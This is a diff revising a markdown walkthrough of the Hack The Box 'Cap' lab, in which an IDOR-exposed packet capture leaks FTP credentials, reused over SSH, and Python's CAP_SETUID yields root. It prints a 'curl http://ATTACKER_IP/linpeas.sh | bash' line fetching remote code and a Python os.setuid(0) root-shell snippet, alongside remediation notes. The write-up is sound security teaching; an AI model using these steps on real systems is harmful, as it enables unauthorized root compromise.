@@ -32,6 +32,8 @@ CAP_SETUID
 Root
 ```
 
+> **Lab scope:** Hack The Box Cap challenge environment only. Flags and sensitive values are omitted or redacted where applicable.
+
 ---
 
 ## 1. Web Enumeration
@@ -78,8 +80,6 @@ This behavior indicated that the application was not properly enforcing authoriz
 
 The application allowed access to another object by modifying a predictable object identifier.
 
----
-
 ## 2. IDOR → PCAP File
 
 The resource obtained through the IDOR could be downloaded.
@@ -90,13 +90,7 @@ The downloaded file was a packet capture:
 .pcap
 ```
 
-At this point, the important question was:
-
-> What sensitive information could be contained inside the packet capture?
-
-The PCAP was opened in Wireshark for further analysis.
-
----
+I opened the packet capture in Wireshark to inspect the exposed traffic.
 
 ## 3. PCAP Analysis
 
@@ -111,23 +105,7 @@ Username: nathan
 Password: <REDACTED>
 ```
 
-The important observation here was that the IDOR did not directly provide shell access.
-
-Instead, it provided an artifact that contained sensitive authentication material.
-
-The attack chain had therefore become:
-
-```text
-IDOR
-  ↓
-Unauthorized PCAP access
-  ↓
-FTP traffic
-  ↓
-Credential exposure
-```
-
----
+The IDOR exposed authentication material rather than directly granting shell access.
 
 ## 4. Credential Reuse → SSH
 
@@ -153,25 +131,7 @@ nathan
 
 The user flag was then obtained.
 
-The attack chain was now:
-
-```text
-IDOR
-  ↓
-PCAP
-  ↓
-FTP credentials
-  ↓
-Credential reuse
-  ↓
-SSH
-  ↓
-nathan
-```
-
----
-
-# 5. Privilege Escalation Enumeration
+## 5. Privilege Escalation Enumeration
 
 After obtaining a low-privileged shell, the next objective was to identify possible privilege escalation vectors.
 
@@ -189,25 +149,7 @@ From the target:
 curl http://ATTACKER_IP/linpeas.sh | bash
 ```
 
-The command works by downloading `linpeas.sh` from the attacking machine and piping the output directly into Bash.
-
-The basic flow is:
-
-```text
-Attacker
-   |
-   | HTTP GET /linpeas.sh
-   v
-Target
-   |
-   | Execute script
-   v
-LinPEAS
-```
-
----
-
-# 6. Linux Capabilities
+## 6. Linux Capabilities
 
 LinPEAS reported an interesting configuration:
 
@@ -217,29 +159,9 @@ cap_setuid
 cap_net_bind_service
 ```
 
-The important capability was:
+`CAP_SETUID` permits changes to process user IDs. Granting this capability to a general-purpose Python interpreter allowed the low-privileged process to change its identity to UID 0.
 
-```text
-CAP_SETUID
-```
-
-Linux capabilities allow specific privileged operations to be granted to a process without giving it all root privileges.
-
-`CAP_SETUID` allows a process to perform operations related to changing its UID.
-
-Normally, the low-privileged user would not be able to simply change its UID to root:
-
-```text
-UID 0 = root
-```
-
-However, Python had been granted `CAP_SETUID`.
-
-This meant Python could potentially be abused to change the process UID to `0`.
-
----
-
-# 7. Exploiting CAP_SETUID
+## 7. Exploiting CAP_SETUID
 
 Python provides access to the operating system's `setuid()` functionality through the `os` module.
 
@@ -252,43 +174,51 @@ os.setuid(0)
 os.system("/bin/bash")
 ```
 
-The important part is:
+The resulting shell had root privileges, and the root flag was obtained.
 
-```python
-os.setuid(0)
-```
+## 8. Vulnerabilities and Weaknesses
 
-`0` represents the root UID.
+### Insecure Direct Object Reference (IDOR)
 
-Once the process had UID 0, Bash could be launched:
+**Observed evidence:** Changing the numeric resource identifier exposed another downloadable packet capture.
 
-```python
-os.system("/bin/bash")
-```
+**Root cause:** Object-level access restrictions were not enforced for the exposed resource.
 
-The resulting shell had root privileges.
+**Impact:** Unauthorized access to sensitive network captures.
 
-The privilege escalation chain was:
+**Remediation:** Enforce server-side object authorization for every resource and download request.
 
-```text
-Python
-  ↓
-CAP_SETUID
-  ↓
-os.setuid(0)
-  ↓
-UID 0
-  ↓
-/bin/bash
-  ↓
-root
-```
+### Sensitive Information Disclosure
 
-The root flag was then obtained.
+**Observed evidence:** The packet capture contained plaintext FTP authentication traffic.
 
----
+**Root cause:** Credentials were transmitted without encryption and exposed in a downloadable artifact.
 
-# 8. Complete Attack Chain
+**Impact:** Recovery of authentication material.
+
+**Remediation:** Use encrypted protocols, restrict access to captures, and sanitize sensitive diagnostic artifacts.
+
+### Credential Reuse
+
+**Observed evidence:** Credentials recovered from FTP traffic authenticated successfully over SSH.
+
+**Root cause:** The same authentication material was accepted across service boundaries.
+
+**Impact:** Initial operating-system access as a low-privileged user.
+
+**Remediation:** Use unique credentials per service, rotate exposed secrets, and prefer managed SSH keys.
+
+### Linux Capability Misconfiguration
+
+**Observed evidence:** Python 3.8 had CAP_SETUID and exploitation resulted in a root shell.
+
+**Root cause:** A general-purpose interpreter was granted unnecessary process identity privileges.
+
+**Impact:** Local privilege escalation to root.
+
+**Remediation:** Remove unnecessary file capabilities, audit privileged executables, and apply least privilege.
+
+## 9. Complete Attack Chain
 
 ```text
                     Web Application
@@ -330,79 +260,6 @@ The root flag was then obtained.
                      Root Shell
 ```
 
----
+## 10. Key Takeaways
 
-# 9. Vulnerabilities and Weaknesses
-
-## IDOR
-
-The web application allowed resources to be accessed by manipulating a predictable numeric identifier without properly validating authorization.
-
-**Impact:** Unauthorized access to a PCAP file containing sensitive information.
-
----
-
-## Sensitive Information Disclosure
-
-The exposed PCAP contained plaintext FTP authentication traffic.
-
-**Impact:** An attacker who obtained the PCAP could recover valid credentials.
-
----
-
-## Credential Reuse
-
-The credentials recovered from the PCAP were reused for SSH authentication.
-
-**Impact:** Credentials exposed through one service could be used to gain access to another service.
-
----
-
-## Linux Capability Misconfiguration
-
-Python was configured with:
-
-```text
-CAP_SETUID
-```
-
-This allowed a low-privileged user to execute Python code capable of changing the process UID to `0`.
-
-**Impact:** Local privilege escalation to root.
-
----
-
-# 10. Key Takeaways
-
-The most valuable lesson from this machine was not a single vulnerability.
-
-The important part was understanding how individual findings could be chained together.
-
-```text
-Finding
-   ↓
-What capability does this give me?
-   ↓
-Can I obtain sensitive information?
-   ↓
-Can that information become credentials?
-   ↓
-Can those credentials cross another trust boundary?
-   ↓
-After gaining access, what privilege boundaries exist?
-```
-
-The final attack path was:
-
-```text
-IDOR
-→ PCAP
-→ Credential Exposure
-→ Credential Reuse
-→ SSH
-→ Linux Capability
-→ CAP_SETUID
-→ Root
-```
-
-This machine was a useful exercise in moving from **individual vulnerability discovery** toward **attack-chain reasoning**.
+Cap demonstrates how a web access-control failure can expose authentication material that crosses a separate service boundary. The combination of credential reuse and excessive Linux capabilities converted a limited disclosure into full system compromise.
